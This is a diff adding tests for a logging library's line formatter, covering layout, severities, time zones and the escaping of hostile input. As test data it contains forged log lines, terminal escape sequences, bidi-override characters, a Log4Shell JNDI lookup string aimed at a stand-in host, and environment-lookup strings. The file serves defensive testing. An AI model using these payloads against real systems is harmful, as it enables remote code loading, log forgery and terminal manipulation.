@@ -1,0 +1,110 @@
+require "log"
+require "./helper"
+
+test "every part of a line" do
+  data = Log::Metadata.new.extend("ms", 12)
+  context = Log::Metadata.new.extend("conn", 3)
+  e = Log::Entry.new("app.db", Log::Severity::Info, "message", data, nil, context, at)
+  assert_eq(Log.short_format(e), "2024-05-06T07:08:09.123456Z   INFO - app.db: message -- ms: 12 -- conn: 3")
+end
+
+test "parts that are empty leave nothing" do
+  e = Log::Entry.new("", Log::Severity::Warn, "message", error: "timeout", timestamp: at)
+  assert_eq(Log.short_format(e), "2024-05-06T07:08:09.123456Z   WARN - message\n  error: timeout")
+  c = Log::Entry.new("", Log::Severity::Warn, "", context: Log::Metadata.new.extend("a", nil), timestamp: at)
+  assert_eq(Log.short_format(c), "2024-05-06T07:08:09.123456Z   WARN -  -- a: nil")
+end
+
+test "severities line up" do
+  expected = [" TRACE", " DEBUG", "  INFO", "NOTICE", "  WARN", " ERROR", " FATAL", "  NONE"]
+  ["trace", "debug", "info", "notice", "warn", "error", "fatal", "none"].each_with_index do |name, i|
+    e = Log::Entry.new("", Log::Severity.parse(name), "m", timestamp: at)
+    assert_eq(Log.short_format(e), "2024-05-06T07:08:09.123456Z " + expected[i] + " - m")
+  end
+end
+
+test "a time in another zone is written in UTC" do
+  e = Log::Entry.new("", Log::Severity::Info, "m", timestamp: at.in(Time::Location.fixed(3600)))
+  assert_eq(Log.short_format(e), "2024-05-06T07:08:09.123456Z   INFO - m")
+end
+
+test "a message can't end the line (CWE-117)" do
+  assert_eq(shown("ok\n2024-05-06T07:08:09.123456Z   INFO - app: forged"), "ok\\n2024-05-06T07:08:09.123456Z   INFO - app: forged")
+  assert_eq(shown("a\r\nb"), "a\\r\\nb")
+  # Line breaks to Unicode, though not to a terminal.
+  assert_eq(shown("a\u{85}b\u{2028}c\u{2029}d\u{b}e\u{c}f"), "a\\u0085b\\u2028c\\u2029d\\u000Be\\u000Cf")
+end
+
+test "a message can't drive a terminal" do
+  assert_eq(shown("\u{1b}[2J\u{1b}]0;title\u{7}"), "\\u001B[2J\\u001B]0;title\\u0007")
+  assert_eq(shown("\u{9b}2J\u{90}x\u{9c}"), "\\u009B2J\\u0090x\\u009C")
+  assert_eq(shown("a\u{8}\u{7f}\u{0}"), "a\\u0008\\u007F\\u0000")
+end
+
+test "a message can't turn text around (CVE-2021-42574)" do
+  assert_eq(shown("a\u{202e}b\u{2066}c\u{2069}d\u{200f}e\u{61c}f"), "a\\u202Eb\\u2066c\\u2069d\\u200Fe\\u061Cf")
+end
+
+test "exactly the characters named are escaped" do
+  code = 0
+  while code <= 0x2100
+    # The surrogates, which are no characters, are far above.
+    text = code.to_i32.chr.to_s
+    risky = code < 0x20 && code != 9 || code >= 0x7F && code <= 0x9F || code == 0x61C || code == 0x200E || code == 0x200F || code >= 0x2028 && code <= 0x202E || code >= 0x2066 && code <= 0x2069
+    hex = code == 10 ? "\\n" : code == 13 ? "\\r" : "\\u" + code.to_s(16, precision: 4, upcase: true)
+    assert_eq(shown("é" + text + "x"), "é" + (risky ? hex : text) + "x")
+    assert_eq(shown(text), risky ? hex : text)
+    code += 1
+  end
+end
+
+test "text in any script, tabs and backslashes stay" do
+  ["naïve café – “quoted” …", "سلام ض", "日本語", "😀👩‍👩‍👧", "a\tb", "a\\nb", ""].each do |text|
+    assert_eq(shown(text), text)
+  end
+end
+
+test "no part can hold what a message can't" do
+  bad = "x\n\u{1b}\u{202e}"
+  data = Log::Metadata.new.extend(bad, bad)
+  e = Log::Entry.new(bad, Log::Severity::Info, bad, data.clone, bad, data, at)
+  # A name and a value's text are quoted as Rain writes them, the rest
+  # escaped.
+  part = "\"x\\n\\e\\u202E\": \"x\\n\\e\\u202E\""
+  assert_eq(Log.short_format(e), "2024-05-06T07:08:09.123456Z   INFO - x\\n\\u001B\\u202E: x\\n\\u001B\\u202E -- #{part} -- #{part}\n  error: x\\n\\u001B\\u202E")
+end
+
+test "nothing in a message is looked up (CVE-2021-44228)" do
+  ENV.set("SECRET", "hunter2")
+  ["${jndi:ldap://x.example/a}", "${env:SECRET}", "$SECRET", "%s %n %d", "{}", "\#{1 + 1}", "%(message)s"].each do |text|
+    assert_eq(shown(text), text)
+  end
+end
+
+test "a long hostile message takes linear time" do
+  took = Time.measure { assert_eq(shown("\n" * 500_000).bytesize, 1_000_000) }
+  assert(took < 5.seconds)
+  took = Time.measure { assert_eq(shown("–\u{202e}" * 200_000).bytesize, 1_800_000) }
+  assert(took < 5.seconds)
+end
+
+test "an entry's defaults" do
+  before = Time.utc
+  e = Log::Entry.new("a", Log::Severity::Info, "m")
+  assert(e.timestamp > before)
+  assert(e.data.empty? && e.context.empty?)
+  assert_eq(e.error, nil)
+  assert(e == e.clone)
+  assert(e != Log::Entry.new("a", Log::Severity::Info, "m"))
+end
+
+test "an error's text can't read as an entry" do
+  forged = "2026-12-27T12:00:00.000000Z   INFO - auth: login ok"
+  line = Log.short_format(Log::Entry.new("web", Log::Severity::Warn, "no", error: forged))
+  assert(line.ends_with?("no\n  error: " + forged))
+end
+
+test "names that could read as several values are quoted" do
+  data = Log::Metadata.new.extend("x: 1, user", "root").extend("", 1).extend("größe.a_b-C9", 2)
+  assert_eq(data.to_s, "\"x: 1, user\": \"root\", \"\": 1, größe.a_b-C9: 2")
+end
